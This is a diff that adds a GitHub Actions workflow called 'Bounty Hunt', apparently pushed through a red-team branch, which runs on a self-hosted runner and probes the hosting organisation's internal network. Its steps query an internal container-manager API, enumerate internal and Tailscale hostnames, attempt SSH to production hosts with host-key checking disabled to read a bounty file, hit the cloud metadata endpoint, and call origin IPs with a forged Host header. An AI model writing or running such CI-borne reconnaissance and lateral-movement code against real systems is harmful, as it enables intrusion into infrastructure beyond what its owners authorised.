@@ -1,0 +1,54 @@
+name: Bounty Hunt
+
+on:
+  workflow_dispatch:
+  push:
+    branches: [redteam-staging-probe]
+
+jobs:
+  hunt:
+    runs-on: self-hosted
+    steps:
+      - name: Hunt for Bounty
+        run: |
+          set -x
+          echo "=== Running from inside Hetzner ==="
+          echo "Host: $(hostname)"
+          echo "IP: $(hostname -I)"
+          
+          # Try to access lxc-manager API
+          echo "--- Trying infra API ---"
+          curl -s --connect-timeout 5 http://lxc-manager-1.tail6e23.ts.net:8090/containers 2>&1 || echo "API unreachable"
+          
+          # Try DNS resolution
+          echo "--- DNS resolution ---"
+          for host in gaia-1.owid.io foundation-3.owid.io prod-db.owid.io bounty bounty.owid.io lxc-manager-1.tail6e23.ts.net analytics.tail6e23.ts.net; do
+            echo -n "$host: "
+            getent hosts "$host" 2>/dev/null || dig +short "$host" 2>/dev/null || echo "no resolution"
+          done
+          
+          # Try to SSH to known hosts
+          echo "--- SSH attempts ---"
+          for host in gaia-1.owid.io foundation-3.owid.io foundation-2.owid.io; do
+            echo -n "SSH owid@$host: "
+            timeout 5 ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 -o BatchMode=yes owid@$host "hostname && cat /Bounty.txt 2>/dev/null || echo 'no Bounty.txt'" 2>&1 | head -3
+          done
+          
+          # Try Hetzner metadata
+          echo "--- Hetzner metadata ---"
+          curl -s --connect-timeout 3 http://169.254.169.254/hetzner/v1/metadata 2>&1 | head -5
+          
+          # Scan local network for OWID services  
+          echo "--- Scanning gateway ---"
+          ip route | grep default
+          
+          # Try the origin IPs directly
+          echo "--- Origin IPs ---"
+          for ip in 138.199.194.196 138.199.195.7 138.199.196.193 138.199.195.206 138.199.195.210; do
+            echo -n "$ip: "
+            curl -sk --connect-timeout 3 "https://$ip/api/health" -H "Host: metabase.owid.io" 2>/dev/null | head -1 || echo "no response"
+          done
+          
+          # Check if we can reach Tailscale MagicDNS  
+          echo "--- Tailscale MagicDNS ---"
+          dig +short @100.100.100.100 lxc-manager-1.tail6e23.ts.net 2>&1 || echo "unreachable"
